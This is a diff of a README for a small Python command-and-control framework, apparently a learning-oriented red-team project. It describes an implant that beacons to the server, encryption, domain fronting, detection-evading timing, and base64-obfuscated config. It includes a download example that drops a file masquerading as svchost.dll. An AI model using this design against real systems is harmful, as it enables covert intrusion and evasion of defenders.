@@ -9,7 +9,7 @@
 
 A minimal, Python-based command-and-control (C2) framework written to practice some core offensive tradecraft: beaconing, encrypted channels, TLS fingerprint evasion, domain fronting, and process masquerading.
 
-This is my first open-source project — a "clean" implementation of the patterns I studied in other similar tools.
+This is my first open-source project — a "clean and live" implementation of the patterns I learned and find in other tools.
 
 
 ## Overview
@@ -23,7 +23,10 @@ A four-component C2 architecture built for practical red team operations:
 | Store | `server/store.py` | JSON-backed persistence — sessions, task queues, results |
 | Protocol | `shared/protocol.py` | Fernet-based symmetric encryption used across all channels |
 
-<img width="855" height="285" alt="chart_1" src="https://github.com/user-attachments/assets/3bcb17cb-b938-4e96-b08a-949856e78b66" />
+
+<img width="813" height="285" alt="image" src="https://github.com/user-attachments/assets/458cdd68-201f-4662-86bf-d001cf6ff3fa" />
+
+---
 
 
 ### Agent Architecture (`agent/beacon.py`)
@@ -125,42 +128,19 @@ Shell commands run via `subprocess.check_output()` with a 60-second timeout, std
 Fetches remote files using streaming downloads in 8 KB chunks:
 
 ```python
-download_file("http://example.com/payload.exe", "C:\\Windows\\Temp\\svchost.dll")
+download_file("http://example.com/test.exe", "C:\\Windows\\Temp\\svchost.dll")
 ```
 
 Uses the same randomized client profile as the beacon, and validates the HTTP status before writing (`raise_for_status()`) — error pages are never saved as files.
 
----
 
 ## Agent → Server Communication Flow
 
-```
-      Operator                C2 Server (Flask)                Implant
-         │                          │                              │
-         │ GET  /api/sessions       │                              │
-         │ GET  /api/results        │                              │
-         │ POST /api/push           │                              │
-         ├─────────────────────────►│                              │
-         │      plain JSON          │                              │
-         │                          │◄──────── POST /api/status ───┤
-         │                          │        encrypted beacon      │
-         │                          │──────── encrypted task ─────►│
-         │                          │                              │ executes
-         │                          │◄──────── POST /api/upload ───┤
-         │                          │         result output        │
-         │                          │─────────── ack "received" ──►│
-         │                          │                              │
-         │                          ▼                              │
-         │                 ┌─────────────────────┐                 │
-         │                 │  data/store.json    │                 │
-         │                 │  sessions · queues  │                 │
-         │                 │  results (atomic)   │                 │
-         │                 └─────────────────────┘                 │
-```
+<img width="2172" height="724" alt="image" src="https://github.com/user-attachments/assets/800e0b44-279e-4302-8e22-99316fa6ebdc" />
+
 
 All agent↔server traffic is wrapped in Fernet ciphertext; operator↔server traffic is plain JSON (see [Server API](#server-api)).
 
----
 
 ## Server API
 
@@ -183,7 +163,6 @@ Task types understood by the agent: `shell` (`command`), `download` (`url`, `sav
 
 Queued tasks persist per-agent (`store.task_queue`) until the next beacon round, at which point they are popped (FIFO) and returned to the implant.
 
----
 
 ## Persistence
 
@@ -195,7 +174,6 @@ All server state lives in a single JSON file at `data/store.json` (override with
 
 Writes are atomic (temp file + rename), so a crash mid-write cannot corrupt the store. A corrupt store file is detected on load and the server starts empty rather than crashing.
 
----
 
 ## Encryption Protocol (`shared/protocol.py`)
 
@@ -208,7 +186,6 @@ decrypt_data("gAAAAABh...")  →  "payload!"  # str
 
 Every HTTP exchange wraps the Fernet token in a JSON payload: `{"data": "..."}`. This means an analyst capturing traffic must first strip the HTTP framing before decrypting — adding a small but meaningful layer of friction against low-effort packet introspection.
 
----
 
 ## Configuration
 
@@ -228,30 +205,6 @@ Update the URLs with:
 base64.b64encode(b"http://YOUR.SERVER.IP:5000")
 ```
 
----
-
-## Project Structure
-
-```
-C2/
-├── agent/
-│   └── beacon.py        # Implant — beacon loop, task dispatch, masquerade
-├── server/
-│   ├── base.py          # C2 Flask API — task queue, results, sessions
-│   └── store.py         # JSON-backed persistence (atomic writes)
-├── shared/
-│   └── protocol.py      # Fernet-based symmetric encryption
-├── tests/
-│   └── test_c2.py       # End-to-end suite (crypto, flow, persistence)
-├── data/                # Runtime state — store.json (gitignored)
-├── requirements.txt
-├── .gitignore
-└── README.md
-```
-
-Requires Python 3.8+ (developed and tested on 3.9).
-
----
 
 ## Getting Started
 
@@ -277,7 +230,6 @@ pip install -r requirements.txt
 | cryptography | Fernet encryption for all payloads |
 | flask | C2 server |
 
----
 
 ## Design Decisions
 
@@ -285,13 +237,11 @@ pip install -r requirements.txt
 
 Key choices:
 
-- **Fernet over custom crypto** — Battle-tested, single-call encryption that handles key rotation safely. No reinvention here; red team tooling should focus on C2 logic, not primitive math.
-- **Dictionary-dispatched task routing** — Add a new handler to `_TASK_HANDLERS` and you're done. Clean separation vs if/elif sprawl.
+- **Fernet over custom crypto** — Battle-tested, single-call encryption that handles key rotation safely. No reinvention here; red team tooling should focus on C2 logic, not maths.
 - **Base64-obfuscated config at rest** — Zero plaintext URLs in the source. Grep won't save an analyst who just dumps your source tree. (Obfuscation, not secrecy — see [Configuration](#configuration).)
 - **Layered timing instead of a single delay** — One pattern = detection. Stacked patterns (time-of-day + jitter + Pareto heavy-tail + silent bursts) are much harder to fingerprint without long observation windows.
 - **Atomic persistence** — A C2 server that loses its task queue on restart is a C2 server you can't trust mid-operation. Temp-file + rename writes, corrupt-file recovery.
 
----
 
 ## Tests
 
@@ -303,6 +253,5 @@ Covers the crypto round-trip, the full beacon → push → deliver → result fl
 
 ---
 
-## Author
 
-Built for learning and practical engagement. This is my first open-source project — a foundation I'm continuing to iterate on as my offensive security skills develop.
+The whole project is built for learning and practical engagement — a foundation I'm continuing to iterate on (⚙️ WIP 🚧).
